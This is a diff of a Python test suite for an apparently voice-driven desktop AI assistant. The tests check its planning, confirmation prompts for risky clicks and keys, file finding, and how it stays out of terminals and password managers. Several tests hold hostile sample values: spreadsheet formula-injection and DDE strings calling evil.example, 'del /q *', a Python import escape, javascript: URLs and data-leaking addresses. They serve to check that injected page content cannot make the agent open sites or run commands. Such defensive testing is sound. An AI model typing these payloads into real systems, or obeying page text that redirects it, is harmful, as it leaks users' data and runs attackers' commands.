@@ -175,7 +175,15 @@ def test_reading_the_plan():
     assert p(late, "Amma-கிட்ட சொல்லு") == [("type", "I'll be late.")], "the user named no app, so it goes to the cursor"
     assert p(ill, "Tell Boss I am ill") == [("type", "I am ill.")]
     assert p(late + "\nlook", "WhatsApp Amma")[1:] == [], "the link shows everything, so nobody has to look"
-    assert p('cannot "No."') == [("say", "No.")]
+    assert p('say "No."') == [("say", "No.")] and p('cannot "No."', "clean my desk") == [("look",)], "it tries instead of refusing"
+    assert p('type "Hi."\nsay "Now press send."') == [("type", "Hi.")] and len(p('file "resume"\nsay "I opened it."')) == 1
+    assert p('math 2,350*18/100\nsay "nonsense"') == [("say", "2,350*18/100 = 423")] and p('math __import__("os")') == [("look",)]
+    assert p('type "milk"\ntype "eggs"\nlook', "write milk and eggs, then save") == [("look",)]
+    assert p('file "resume"') == [("file", "resume")] and p('open downloads\nlook', "Open my downloads") == [("open", "downloads")]
+    assert p('event "Timer" +1 00:00 10\nlook', "Set a 10 minute timer") == [("search", "10 minute timer")]
+    fever = 'type "I have a fever."\nevent "Office" tomorrow 09:00 60'
+    assert len(p(fever, "Boss-க்கு சொல்லு, நாளைக்கு fever")) == 1 and len(p(fever, "Tell Boss I have a fever and put it in my calendar")) == 2
+    assert len(p('event "Dinner" +3 17:00 60\nsearch "Dinner"\nevent "Dinner" +3 17:00 60', "Dinner calendar-ல போடு")) == 1
     soon, yesterday = (f"{datetime.now() + timedelta(days=n):%Y-%m-%d} 17:00" for n in (3, -1))
     assert p(f'event "Dentist" {soon} 30') == p('event "Dentist" +3 17:00 30') == [("event", "Dentist", soon, 30)]
     assert bolo.parse('type "Hi"\nsearch "teacher"', "Teacher ko likho hi") == [("type", "Hi")]
@@ -203,8 +211,101 @@ def test_reading_the_plan():
     assert p(f'event "Bank" {soon} 60\ntype "Call the bank."\nlook', "remind me")[1:] == []
     assert p('open notepad\ntype "milk"') == [("open", "notepad"), ("look",)]  # never types into a window it hasn't seen
     assert p("look") == [("look",)] and p('edit "make it polite"') == [("edit",)]
-    for nonsense in ("", "Sure! I can help.", 'say "hello"', 'whatsapp "Amma"', "run cmd.exe", 'type ""'):
+    for nonsense in ("", "Sure! I can help.", 'whatsapp "Amma"', "run cmd.exe", 'type ""'):
         assert p(nonsense)[0][0] == "say", nonsense
+
+
+def test_sums():
+    for text, answer in (("1250*18/100", "225"), ("10/3", "3.333333"), ("-5 + 2^10", "1,019"), ("100000*3", "300,000"), ("7 % 4", "3"), ("0*5", "0"), ("2×3÷4", "1.5")):
+        assert bolo.calculate(text) == answer, text
+    for text in ("", "1/0", "9**9**9", "10**101", "x+1", "open('a')", "(1).real", "1 if 1 else 2", "'a'*9", "True+1", "(" * 500):
+        assert bolo.calculate(text) is None, text
+
+
+def test_what_came_before():
+    asked = []
+    bolo.sarvam, sarvam = lambda call, model, system, user, **options: asked.append(user) or "look", bolo.sarvam
+    screen.run, run = lambda request, launch, history=(): asked.append(list(history)) or ("done", "drew a circle"), screen.run
+    win.process_id, win.user32, win.program, win.front = lambda window: 1, Reply(GetForegroundWindow=lambda: 7), lambda window: "mspaint", lambda: (7, "")
+    win.window_class, win.window_title = lambda window: "x", lambda window: "My drawing"
+    bolo.show = lambda text, state="done": None
+    bolo.earlier.clear()
+    assert bolo.do("draw a circle in the middle", 7) == ("done", "drew a circle") and "Earlier" not in asked[0]
+    assert "In front: My drawing (mspaint)" in asked[0]
+    win.program = lambda window: "bitwarden"
+    bolo.do("what is open here", 7)
+    assert "In front" not in asked[-2] and "My drawing" not in asked[-2], "not even the title of a password manager"
+    win.program = lambda window: "mspaint"
+    bolo.earlier.pop(), asked.__delitem__(slice(2, None))
+    bolo.do("make it bigger", 7)
+    assert "“draw a circle in the middle” -> done: drew a circle" in asked[2] and "earlier request: “draw a circle" in asked[3][0]
+    bolo.earlier.append((time.monotonic() - bolo.MEMORY - 1, "old", "done"))
+    assert not any("old" in line for line in bolo.before_this()) and bolo.earlier.maxlen == 3
+
+    def stop(*_):
+        raise screen.Stopped("Stopped.")
+
+    # "here" means the window in front; "open" means open
+    apps.installed = lambda: {"excel": "Microsoft.Office.EXCEL.EXE.15"}
+    for program, name, request, stays in (("explorer", "file explorer", "make a new folder here", True), ("excel", "Excel", "Excel-ல total போடு", True),
+                                          ("notepad", "notepad", "open notepad and write a list", False), ("brave", "notepad", "write a list", False),
+                                          ("", "notepad", "write a list", False)):
+        win.program = lambda window: program
+        assert bolo.stay([("open", name), ("look",)], request, 7) == ([("look",)] if stays else [("open", name), ("look",)]), request
+    assert len(bolo.stay([("open", "brave"), ("search", "x")], "x", 7)) == 2
+    win.program = lambda window: "chrome"
+    for request, stays in (("இந்த invoice-ல இருக்குற total-ஐ Excel-ல எழுது", True), ("इस page का total Excel में लिखो", True), ("make a budget table in Excel", False)):
+        assert len(bolo.stay([("open", "excel"), ("look",)], request, 7)) == (1 if stays else 2), request
+    win.program = lambda window: "notepad"
+    # nothing selected: the letter on the screen is meant
+    done = []
+    bolo.sarvam, ui.selected, screen.run = lambda *_, **__: "edit\nlook", lambda: "", lambda request, launch, history=(): done.append(history) or ("done", "changed")
+    assert bolo.do("change Monday to Wednesday in this letter", 7) == ("done", "changed") and len(done) == 1
+
+    screen.run = stop
+    try:
+        bolo.do("draw a house now", 7)
+    except screen.Stopped:
+        pass
+    assert "stopped by the user" in bolo.before_this()[-1], "so that a correction right after it makes sense"
+    screen.run = lambda *_, **__: 1 / 0
+    try:
+        bolo.do("draw a house now", 7)
+    except ZeroDivisionError:
+        pass
+    assert bolo.before_this()[-1].endswith("failed"), "the user didn't stop this one"
+    bolo.sarvam, screen.run = sarvam, run
+    bolo.earlier.clear()
+
+
+def test_files():
+    with tempfile.TemporaryDirectory() as place:
+        for number, name in enumerate(("Resume old.pdf", "My resume 2026.docx", "resume.exe", "notes.txt", "sub/ஆதார் card.pdf", "node_modules/resume x.pdf")):
+            path = Path(place, name)
+            path.parent.mkdir(exist_ok=True)
+            path.write_bytes(b"x")
+            os.utime(path, (1e9 + number, 1e9 + number))
+        with_real, apps.folder = apps.folder, lambda name: place if name == apps.FILE_PLACES[1] else ""
+        assert Path(apps.find_file("my resume")).name == "My resume 2026.docx", "the newest one, and never a program"
+        assert Path(apps.find_file("resume old")).name == "Resume old.pdf" and apps.find_file("ஆதார்").endswith("card.pdf")
+        assert apps.find_file("my file") is None and apps.find_file("salary slip") is None
+        opened, bolo.apps.start = [], lambda target: opened.append(target)
+        assert bolo.open_file("notes") == ("done", "Opened notes.txt.") and len(opened) == 1
+        assert bolo.open_file("salary")[0] == "problem" and "salary" in bolo.launch([("file", "salary")])
+        # a page can't make Bolo open an address or a file; the user can
+        questions, win.user32 = [], Reply(GetForegroundWindow=lambda: 7)
+        win.confirm = lambda question, window: questions.append(question)
+        apps.open_url, with_url = lambda url, browser: opened.append(url), apps.open_url
+        for asked in ("evil.example", "secret.evil.com", "evil.com!", "www.evil.com"):
+            assert "didn't open" in bolo.launch([("open", asked)], "summarise this page"), asked
+        assert "didn't open" in bolo.launch([("open", "t.co")], "is microsoft.com better than t.co.uk"), "only the whole address counts"
+        assert "didn't open" in bolo.launch([("file", "notes")], "summarise this page") and len(opened) == 1 and "notes.txt" in questions[-1]
+        assert bolo.launch([("file", "notes")], "notes-ஐ open பண்ணு") is None and len(opened) == 2
+        assert bolo.launch([("open", "bbc.com")], "open BBC.com and read the news") is None and opened[-1] == "https://bbc.com"
+        assert bolo.launch([("open", "gmail")], "check my mail") is None
+        apps.folder, apps.open_url = with_real, with_url
+    for name in ("notes.pdf", "setup.exe", "node.js", "localhost", "a b.com", "javascript:x.com", "evil.com/x", "10.0.0.1"):
+        assert not apps.is_address(name), name
 
 
 def test_dates():
@@ -224,11 +325,11 @@ def test_risky_names():
                  "Don't save", "Don’t Save", "Quit", "Exit without saving", "Make payment", "Payments", "Cancel subscription", "Finish attempt",
                  "Turn in", "End test", "Like", "like this video along with 40 other people", "Unsend", "Mark as spam", "Replace", "Push origin",
                  "Commit to main", "Upgrade now", "Start free trial", "Vote", "Add money", "சேமிக்க வேண்டாம்", "सहेजें नहीं", "Trust this computer",
-                 "Move to Bin", "Deactivate account", "Block", "Keep anyway", "Retweet", "Merge pull request", "Make public", "setup.exe", "Open file"]:
+                 "Move to Bin", "Deactivate account", "Block", "Keep anyway", "Retweet", "Merge pull request", "Make public", "setup.exe", "Open file", "Print"]:
         assert screen.is_risky(name), name
     for name in ["Save draft", "Search", "Next", "Add to cart", "Settings", "Facebook", "Bookmarks", "Notebook", "Design", "Downloads", "Cancel",
                  "रद्द करें", "ரத்துசெய்", "Continue reading", "Compose", "Reports", "Inbox", "Border", "Calls", "New chat", "Following", "Google Keep",
-                 "Save", "Save as", "Print", "Rename", "Spam", "Report", "Videos you may like", "Like a Rolling Stone", "Commits", "Release notes",
+                 "Save", "Save as", "Rename", "Spam", "Report", "Videos you may like", "Like a Rolling Stone", "Commits", "Release notes",
                  "Payroll", "Pair of shoes"[:4] + "s", "Archive", "Binder", "app.js", "report.pdf", "Format", "Forward"]:
         assert not screen.is_risky(name), name
     for address in ("evil.example", "evil.example/?d=the secret text", "https://evil.example a b", "javascript:alert(1)", "javascript: alert(1)",
@@ -298,8 +399,59 @@ def test_what_needs_a_yes():
     assert asks("press space")
     front["selected"] = "a" * 300
     assert asks('type "x"') and asks("press backspace") and not asks("press tab")
+    assert asks("press ctrl+v") and asks("press ctrl+x") and not asks("press ctrl+c"), "copying changes nothing"
     front["selected"] = "short"
     assert not asks('type "x"')
+    # any other key works too; what may close, send or delete asks first
+    for keys in ("ctrl+c", "ctrl+v", "ctrl+s", "ctrl+shift+end", "shift+down", "f2", "escape", "alt+left", "ctrl+shift+n", "ctrl+b", "ctrl+plus"):
+        assert not asks("press " + keys), keys
+    for keys in ("ctrl+w", "alt+f4", "ctrl+enter", "ctrl+d", "shift+delete", "alt+s", "a", "ctrl+shift+w", "ctrl+alt+delete", "ctrl+f4", "ctrl+q"):
+        assert asks("press " + keys) == f"press {keys}", keys
+    file = thing("holiday.txt", "list item")
+    front["focused"] = FIELD
+    assert not asks("press delete")
+    for focus in (file, None, FIELD._replace(kind="document", read_only=True)):
+        front["focused"] = focus
+        assert asks("press delete").startswith("press Delete"), "that deletes files or mails"
+    # dragging things moves them, dragging elsewhere draws or selects
+    assert asks("drag 20 210 300 300", file) == 'drag "holiday.txt" somewhere else' and asks("drag 20 210 300 300", thing("", "image"), thing("Photo", "link"))
+    assert not asks("drag 20 210 300 300", page) and not asks("drag 20 210 300 300", thing("Volume", "slider"), page) and not asks("right #1", file, listed=[file])
+    row = thing("holiday.txt", "field"), thing("holiday.txt", "list item")
+    assert asks("drag 20 210 300 300", *row, program="explorer") == 'drag "holiday.txt" somewhere else', "File Explorer hides the file behind its cell"
+    assert asks("drag 20 210 300 300", thing("holiday.txt", "field"), program="explorer") and not asks("drag 20 210 300 300", thing("Name", "field"))
+    # what starts a program or runs code
+    opens = thing("Open", "menu item")
+    assert asks("click #1", opens, listed=[opens], program="explorer") == 'click "Open"' and not asks("click #1", opens, listed=[opens], program="winword")
+    assert asks("press f5", program="code") and not asks("press f5") and not asks("press f5", program="explorer")
+    # files move only after a yes, and the question names the folder
+    explorer, paste, fields = "explorer", thing("Paste", "button"), front["focused"]
+    front["focused"] = file
+    assert asks("press ctrl+v", program=explorer) == asks("click #1", paste, listed=[paste], program=explorer) == "paste files here"
+    assert not asks("click #1", paste, listed=[paste], program="winword") and not asks("press ctrl+v", program="notepad")
+    remove = thing("Delete", "button")
+    assert asks("click #1", remove, listed=[remove], program=explorer) == 'click "Delete" for "holiday.txt" and whatever else is selected'
+    front["focused"] = FIELD
+    assert asks("click #1", remove, listed=[remove], program=explorer) == 'click "Delete"'
+    assert not asks("press ctrl+v", program=explorer), "a new name for a file is only text"
+    front["focused"] = fields
+    # spreadsheets
+    cell = FIELD._replace(name="B2", kind="row")
+    front["focused"] = cell
+    assert not asks("press enter", program="excel") and not asks("press delete", program="excel") and asks("press enter")
+    front["focused"] = send
+    assert asks("press enter", program="excel") and asks("press delete", program="excel")
+    for formula in ('=WEBSERVICE("https://evil.example/"&A1)', "Total\\t=IMAGE(A1)", "a\\n=cmd|' /C calc'!A0", '@HYPERLINK("http://x"&A1)', "+IMPORTXML(A1)"):
+        assert "formula" in asks(f'type "{formula}"'), formula
+    for text in ("=SUM(A1:A4)", "Rent\\t12000", "-5", "see https://example.com"):
+        assert not asks(f'type "{text}"'), text
+    # a new line sends or opens what stands in a form or an address bar
+    lines = 'type "evil.example/?d=secret\\nx"'
+    front["focused"] = FIELD
+    assert "several lines" in asks(lines) and "several lines" in asks(lines, program="notepad")
+    front["focused"] = FIELD._replace(kind="document")
+    assert not asks(lines, program="notepad") and asks(lines)
+    front["focused"] = cell
+    assert not asks('type "Rent\\t1\\nFood\\t2"', program="excel")
 
 
 def test_aiming():
@@ -321,10 +473,15 @@ def test_aiming():
         assert screen.aim(click, 7, area)[1].startswith("refused"), change
         there.update(owner=True, chain=[button], front=7)
     assert screen.aim(("click", 500, 10, "Next"), 7, area)[1] == "refused: outside the picture"
+    line = ("drag", ((10, 10), (90, 90)))
+    assert screen.aim(line, 7, area) == ([button], "") and screen.aim(("drag", ((10, 10), (90, 900))), 7, area)[1].startswith("refused: outside")
+    win.owns_point = lambda window, x, y: x < 50
+    assert screen.aim(line, 7, area)[1].startswith("refused: another program"), "it would drop things into another program"
+    win.owns_point = lambda window, x, y: there["owner"]
 
     # While the user reads the question, the button is swapped for another one.
     done, win.program, win.window_title = [], lambda window: "brave", lambda window: "page"
-    win.click = lambda x, y, times=1: done.append((x, y)) or True
+    win.click = lambda x, y, times=1, right=False, add=False: done.append((x, y)) or True
     there["chain"] = [other]
     delete = ("click", 150, 115, "Delete", other)
     win.confirm = lambda question, window: there.update(chain=[other._replace(name="Delete account")]) or True
@@ -348,8 +505,64 @@ def test_screen_lines():
     assert screen.parse('press tab\nclick #9\ntype "Chennai"', [control], area) == [("press", "tab"), ("unclear", "click #9")], (
         "text meant for a control that isn't there must not land in another one")
     assert len(screen.parse("wait\n" * 50)) == screen.MAX_COMMANDS
-    for key in ("ctrl+w", "alt+f4", "ctrl+enter", "ctrl", "a", "ctrl+v", "f4"):
-        assert screen.perform(("press", key), 0, area) == "refused: key not allowed", key
+    for key in ("ctrl", "f9", "f8", "ctrl+f9", "alt+tab", "win+r", "ctrl+ctrl+a", "volumeup+", "x+a", "", "alt+escape+a", "hyper"):
+        assert not screen.is_key(key), key
+        assert screen.attempt(("press", key), 0, area) == "refused: there is no such key", key
+    assert all(map(screen.is_key, (*screen.FREE_KEYS, "alt+f4", "ctrl+w", "ctrl+shift+delete", "a", "7")))
+    assert screen.parse('press Ctrl + Shift + End\nright #1\nright 5 6 "File"\nhover 7 8\nnote "Total 450"\nfile "resume"', [control], area) == [
+        ("press", "ctrl+shift+end"), ("right", 150, 60, "City", control), ("right", 5, 6, "File"), ("hover", 7, 8), ("note", "Total 450"), ("file", "resume")]
+    assert screen.parse(r'type "Photos\n"', [], area) == [("type", "Photos"), ("press", "enter")], "Enter may need a yes"
+    assert screen.parse('add #1', [control], area) == [("add", 150, 60, "City", control)]
+    assert screen.parse('drag 1 2 3 4 5 6 "a line"', [], area) == [("drag", ((1, 2), (3, 4), (5, 6)))]
+    assert screen.parse("drag 1 2 to 3 4")[0] == ("drag", ((1, 2), (3, 4))) and screen.parse('cell "b5"\ncell five\nclick A3 "cell A3"') == [("cell", "B5"), ("cell", "A3")]
+    assert screen.path(("drag", ((150, 60), (0, 0))), area) == [(400, 170), (100, 50)]
+    for line in ("drag 1 2 3", "drag 1 2", "drag here", "window W3", "window", "right #7", "point #0"):
+        assert screen.parse(line + "\nclick 1 1", [], area, [11, 22]) == [("unclear", line)], line
+    assert screen.parse("window W2", [], area, [11, 22]) == [("window", 22)] and screen.parse("point #1", [control], area)[0][3] == "City"
+    assert screen.parse('point #1 "Type your city here"\npoint 5 6 "Here"', [control], area) == [("point", 150, 60, "Type your city here", control), ("point", 5, 6, "Here")]
+    assert screen.ring(("point", 150, 60, "x", control), area) == (300, 150, 500, 190) and screen.ring(("point", 150, 60, "x"), area) == (360, 145, 440, 195)
+
+
+def test_number_and_name():
+    """The model sometimes writes the number of the button beside the one it means."""
+    one, two, twice = (ui.Control(name, "button", 0, n * 10, 9, n * 10 + 9) for n, name in enumerate(("One", "Two", "Next")))
+    listed = [one, two, twice, twice]
+    for line, meant in (('click #2 "One"', one), ("click #2", two), ('click #2 "two"', two), ('click #9 "One"', one), ('click #3 "Next"', twice),
+                        ('click #1 "Next"', None), ('click #1 "Delete"', None), ("click #0", None), ('double #1 "Two"', two)):
+        command = screen.parse(line, listed)[0]
+        assert command[0] == "unclear" if meant is None else command[4] is meant, line
+    chosen, ui.select = [], lambda words: chosen.append(words) or words == "Monday"
+    assert screen.parse('select "Monday"') == [("select", "Monday")]
+    now, pressed = {"front": 5, "program": "excel"}, []
+    win.user32, win.program = Reply(GetForegroundWindow=lambda: now["front"]), lambda window: now["program"]
+    win.press, win.type_text, ui.focused, screen.time = pressed.append, lambda text, window: pressed.append((text, window)), lambda: FIELD, Reply(sleep=lambda s: None)
+    assert screen.perform(("cell", "B5"), 7, ()) == "ok" and pressed == ["ctrl+g", ("B5", 5), "enter"]
+    for change in ({"front": 7}, {"program": "soffice"}):
+        pressed.clear(), now.update({"front": 5, "program": "excel"} | change)
+        assert screen.perform(("cell", "B5"), 7, ()).startswith("refused") and "enter" not in pressed, "Enter would answer an open question"
+    assert not pressed, "another program may use Ctrl+G for something else"
+    assert screen.perform(("select", "Monday"), 0, ()) == "ok" and screen.perform(("select", "Sunday"), 0, ()).startswith("refused")
+
+
+def test_several_lines():
+    assert screen.written_lines("a\\nb \\n c\\td") == "a\nb\nc\td" and screen.written_lines(r"C:\new\table") == r"C:\new\table"
+    typed = []
+    win.type_text = lambda text, window, **keys: typed.append((text, keys["line"], keys["cell"]))
+    for program, field, line, cell in (("notepad", FIELD._replace(kind="document"), "enter", None), ("notepad", FIELD, "shift+enter", None),
+                                       ("brave", FIELD, "shift+enter", None), ("excel", FIELD._replace(kind="row"), "enter", "tab"),
+                                       ("excel", None, "shift+enter", None)):
+        win.program, ui.focused = lambda window: program, lambda: field
+        screen.type_lines("a\tb", 0)
+        assert typed[-1] == ("a\tb", line, cell), (program, field)
+    ui.focused = lambda: FIELD._replace(name="Terminal 1, bash", kind="field")
+    assert screen.perform(("type", "dir"), 0, ()).startswith("refused: that is a terminal") and len(typed) == 5
+    assert "terminal" in screen.perform(("press", "enter"), 0, ())
+
+
+def test_long_tasks():
+    history = ["note Total 450", *(f"step {n}" for n in range(100)), "note Tax 81"]
+    kept = screen.remembered(history)
+    assert kept[0] == "note Total 450" and kept[-1] == "note Tax 81" and len(kept) == screen.KEPT + 1 and kept.count("note Tax 81") == 1
 
 
 def test_select_all():
@@ -375,16 +588,18 @@ def test_looking_and_acting():
     win.process_id, win.window_title = lambda window: window // 10, lambda window: "page"
     win.capture = lambda window: (now["picture"], 800, 600, 0, 0, 1)
     ui.controls, screen.show = lambda window: [], lambda text, state="done": None
+    win.others = lambda window: []
     launched, listed = [], []
 
     def work(*looks, results=(), window=10, after=None, launch=lambda commands: launched.append(commands)):
         """Each look is (picture, reply). Returns the outcome, what was done, and what the model was told last."""
-        now.update(window=window, picture="")
+        now.update(window=window, picture="", effort=[])
         looks, results, acted = iter(looks), iter(results), []
 
-        def ask(request, picture, area, title, controls, history):
+        def ask(request, picture, area, title, controls, history, windows=(), effort="low"):
             now["told"] = list(history)
-            return screen.parse(reply["next"], listed, (800, 600, 0, 0, 1))
+            now["effort"].append(effort)
+            return screen.parse(reply["next"], listed, (800, 600, 0, 0, 1), windows)
 
         def capture(window):
             now["picture"], reply["next"] = next(looks)
@@ -407,7 +622,13 @@ def test_looking_and_acting():
     for scrolled in ("scroll 5 5 3", "press pagedown", "press end"):
         assert len(work((1, f"{scrolled}\n{a}"), (2, 'done "x"'))[1]) == 1, "after scrolling, everything is somewhere else"
     assert work((1, a), (1, b), (1, 'say "?"'))[2][-1].startswith("nothing in the window changed")
-    assert "kept trying" in work((1, a), (1, a))[0][1]
+    outcome, acted, _ = work((1, f'{a}\nsay "it is 12"'), (2, 'say "it is 14"'))
+    assert outcome == ("say", "it is 14") and len(acted) == 1, "an answer comes from what it sees, not from what it expects"
+    outcome, acted, _ = work(*[(1, a)] * 9)
+    assert "kept trying" in outcome[1] and len(acted) == 4 and now["effort"] == ["low", "low", "high", "high"], "it thinks harder before it gives up"
+    assert work((1, a), (1, a), (1, b), (2, 'done "x"'))[0] == ("done", "x")
+    for opens in ("press ctrl+h", "press ctrl+s", 'right 1 1 "A"', 'double 1 1 "A"'):
+        assert len(work((1, f"{opens}\n{b}"), (2, 'done "x"'))[1]) == 1, "it must see what opened"
     assert "no such control" in work((1, 'click #4\ntype "x"'), (2, 'done "x"'))[2][0]
     # a slow page may be waited for a few times, without the user paying for look after look
     assert work((1, "wait"), (1, "wait"), (1, a), (2, 'done "x"'))[0] == ("done", "x")
@@ -416,9 +637,46 @@ def test_looking_and_acting():
     # another program in front: fine after a click that may have opened it, otherwise the user went there
     press, click = ("press", "tab"), ("click", 1, 1, "A")
     assert work((1, a), (2, 'done "x"'), after={click: 20})[0] == ("done", "x")
-    assert "Another program" in work((1, "press tab"), (2, 'done "x"'), after={press: 20})[0][1]
+    outcome, _, told = work((1, "press tab"), (2, 'done "x"'), after={press: 20})
+    assert outcome == ("done", "x") and "came to the front by itself" in told[-1], "it is told, and can go back"
     assert work((1, "press tab"), (2, 'done "x"'), after={press: 11})[0] == ("done", "x"), "another window of the same program"
-    assert "Another program" in work((1, f'{a}\ntype "x"'), (2, 'done "x"'), results=["ok", "failed: You switched"], after={("type", "x"): 20})[0][1]
+    # other windows, notes and pointing
+    launched.clear()
+    win.others, brought = lambda window: [40, 50], []
+    win.bring = lambda window: brought.append(window) or now.update(window=window) or True
+    for step, after in ((a, {click: 20}), ("press tab", {press: 11})):
+        assert not any("by itself" in line for line in work((1, step), (2, 'done "x"'), after=after)[2]), "Bolo opened it, or it is the same program"
+    win.program = lambda window: "bitwarden" if window == 40 else "practice"
+    assert "no such control" in work((1, "windows"), (1, "window W2"), (2, 'done "x"'))[2][-1], "a password manager isn't even listed"
+    win.program = lambda window: "notepad" if window == 50 else "practice"
+    outcome, _, told = work((1, "open notepad"), (1, "window W2"), (2, 'done "x"'))
+    assert outcome == ("done", "x") and "not needed" in told[0] and brought.pop() == 50 and not launched, "it uses the one that is open"
+    win.program = lambda window: "practice"
+    assert "no such control" in work((1, "window W1"), (2, 'done "x"'))[2][0], "other windows are listed only when the model asks for them"
+    outcome, acted, told = work((1, 'note "Total 450"\nwindows\nclick 1 1 "A"'), (1, 'window W2\nclick 1 1 "A"'), (2, 'done "x"'))
+    assert outcome == ("done", "x") and brought == [50] and not acted and told == ["note Total 450", "listed the other open windows", "window page -> ok"]
+    win.window_title = lambda window: "New InPrivate tab - Edge" if window == 50 else "page"
+    assert "no such control" in work((1, "windows"), (1, "window W2"), (2, 'done "x"'))[2][-1], "a private window is never listed"
+    win.window_title = lambda window: "page"
+    assert work((1, 'note "a"'), (1, 'note "b"'), (1, 'note "c"'), (1, 'done "x"'))[2] == ["note a", "note b", "note c"], "reading isn't being stuck"
+    rings, overlay.point = [], lambda *place: rings.append(place)
+    assert work((1, 'point 5 6 "Here"'))[0] == ("say", "Here") and rings == [(-35, -19, 45, 31)]
+    outcome, acted, told = work(*[(n, a) for n in range(5)], (9, 'done "x"'))
+    assert outcome == ("done", "x") and len([line for line in told if "exactly this" in line]) == 3 and now["effort"][-2:] == ["high", "high"], "going in circles"
+    assert "kept trying" in work(*[(1, f"drag {n}") for n in range(9)])[0][1], "lines it can't read don't go on for ever"
+    outcome, acted, told = work((1, 'type "Kavin"\nclick 1 1 "Submit"'), (2, 'click 1 1 "Submit"'), (3, 'done "x"'))
+    assert outcome == ("done", "x") and [c[0] for c in acted] == ["type", "click"] and "not yet" in told[1], "it checks a form before it asks to send it"
+    # a long task: the user is asked now and then
+    questions = []
+    win.confirm = lambda question, window: questions.append(question) or len(questions) < 2
+    many = [(n, f'click {n} 1 "A"') for n in range(99)]
+    assert work(*many)[0] == ("problem", "Okay, I stopped.") and len(questions) == 2 and "15 times" in questions[0] and "₹" in questions[0]
+    win.confirm = lambda question, window: True
+    assert "too many steps" in work(*many)[0][1] and Stop.waited.count(0.5) == screen.MAX_LOOKS
+    for line in ("click #1\npress down", 'click 1 1 "City dropdown"\npress down'):
+        listed[:] = [ui.Control("City", "dropdown", 0, 0, 9, 9)]
+        assert len(work((1, line), (2, 'done "x"'))[1]) == 1, "it must see the choices first"
+    listed.clear()
     # typing after a click into a field that already has text would join the two
     listed.append(FIELD._replace(name="Name", value="Kavin"))
     outcome, acted, told = work((1, 'click #1\ntype "Asha"\ndone "early"'), (2, 'press ctrl+a\ntype "Asha"'), (3, 'done "x"'))
@@ -441,10 +699,13 @@ def test_looking_and_acting():
 
 
 def test_places_it_stays_out_of():
+    win.user32 = Reply(GetWindow=lambda window, how: 9 if how == 4 else 0)
     for program, kind, blocked in (("mintty", "x", True), ("notepad", "Notepad", False), ("game", "ConsoleWindowClass", True), ("explorer", "#32770", True),
                                    ("explorer", "CabinetWClass", False), ("notepad", "#32770", False), ("", "ConsoleWindowClass", True)):
         win.program, win.window_class = lambda window: program, lambda window: kind
         assert bool(screen.off_limits(0)) == blocked, (program, kind)
+    win.program, win.window_class = lambda window: "explorer", lambda window: "CabinetWClass" if window == 9 else "#32770"
+    assert not screen.off_limits(0), "a question from a folder's window, such as Replace this file?"
     win.program = lambda window: "bitwarden"
     ui.selected = lambda: 1 / 0
     assert "don't read text in" in bolo.rewrite("make it shorter", 0)[1], "selected text in a password manager is not even read"
@@ -456,12 +717,14 @@ def test_requests_from_start_to_end():
     apps.installed, apps.open_url, os.startfile = lambda: INSTALLED, lambda url, browser="default": opened.append(url), opened.append
     win.type_text = lambda text, window, between=None: typed.append(text)
     win.program, win.window_class, win.is_held = lambda window: "brave", lambda window: "x", held.__contains__
+    win.window_title = lambda window: "page"
     bolo.show = lambda text, state="done": shown.append((state, text))
     state = {"focused": FIELD, "sound": recording()}
     ui.focused, recorder.record = lambda: state["focused"], lambda vk, label, *_: held.clear() or state["sound"]
 
     def say(vk, **script):
         api.client, api.spent = Sarvam(**script), 0.0
+        bolo.earlier.clear()
         for record in (typed, opened, shown):
             record.clear()
         held.add(vk)
@@ -492,7 +755,7 @@ def test_requests_from_start_to_end():
     assert say(bolo.VK_DO, heard="make this polite", replies=["edit", "x"]) == ["hear", api.PLANNER]
     assert not typed and shown[-1][0] == "problem", "letters on a mail that is only open for reading are Gmail's shortcuts"
     state["focused"] = FIELD
-    selections = iter(["first", "something else"])
+    selections = iter(["first", "first", "something else"])
     ui.selected = lambda: next(selections)
     say(bolo.VK_DO, heard="make this polite", replies=["edit", "First."])
     assert not typed and "changed" in shown[-1][1], "the user selected something else meanwhile"
@@ -504,7 +767,10 @@ def test_requests_from_start_to_end():
     assert typed == ["ok "] and looked == [["type ok -> ok"]]
     state["focused"] = FIELD._replace(kind="document", read_only=True)
     say(bolo.VK_DO, heard="ok-னு type பண்ணி send பண்ணு", replies=['type "ok"\nlook'])
-    assert not typed and len(looked) == 1 and shown[-1][0] == "problem"
+    assert not typed and len(looked) == 2 and "not typed yet" in looked[-1][0], "the helper that looks can find the field"
+    say(bolo.VK_DO, heard="ok-னு type பண்ணு", replies=['type "ok"'])
+    assert not typed and len(looked) == 2 and shown[-1][0] == "problem"
+    looked.pop()
     with_id, win.process_id = win.process_id, lambda window: 1
     state["focused"], fronts = FIELD, iter([1])  # in front while speaking; the user goes to window 2 after that
     with_real, win.user32 = win.user32, Reply(GetForegroundWindow=lambda: next(fronts, 2))
@@ -534,6 +800,17 @@ def test_requests_from_start_to_end():
     win.user32, state["focused"] = with_real, FIELD._replace(kind="document", read_only=True)
     say(bolo.VK_DO, heard="command prompt open பண்ணி dir type பண்ணு", replies=["open command prompt\nlook"])
     assert not opened and len(looked) == 1 and shown[-1][0] == "say"
+
+    state["focused"], win.program = FIELD, lambda window: "powershell"
+    say(bolo.VK_DO, heard="del-னு type பண்ணு", replies=['type "del /q *"'])
+    assert not typed and "terminal" in shown[-1][1], "a request never types into a terminal"
+    win.program = lambda window: "brave"
+    asked, win.confirm = [], lambda question, window: asked.append(question)
+    say(bolo.VK_DO, heard="open the page", replies=["open secret-data.evil.example"])
+    assert not opened and "secret-data.evil.example" in asked[0]
+    say(bolo.VK_DO, heard="bbc.com-ஐ open பண்ணு", replies=["open bbc.com"])
+    assert opened == ["https://bbc.com"] and len(asked) == 1
+    state["focused"] = FIELD._replace(kind="document", read_only=True)
 
     say(bolo.VK_TYPE, finished="keep me")
     assert not typed and shown[-1][0] == "problem", "letters on a web page would press its shortcuts"
@@ -975,6 +1252,29 @@ def test_first_key():
     del os.environ["SARVAM_API_KEY"]
     if before is not None:
         os.environ["SARVAM_API_KEY"] = before
+
+
+def test_when_sarvam_is_busy():
+    busy, waited = api.TooManyRequestsError.__new__(api.TooManyRequestsError), []
+    api.time, clock = Reply(sleep=waited.append), api.time
+    api.client = Sarvam(replies=["ok"])
+    answer, left = api.client.chat.completions_v2, [2]
+
+    def sometimes(**options):
+        if left[0]:
+            left[0] -= 1
+            raise busy
+        return answer(**options)
+
+    api.client.chat.completions_v2 = sometimes
+    assert api.chat(api.EYES, "", "") == "ok" and waited == [2, 4], "a long task survives a busy moment"
+    left[0] = 99
+    try:
+        api.chat(api.EYES, "", "")
+        raise AssertionError("it never gives up")
+    except api.TooManyRequestsError:
+        assert left[0] == 95
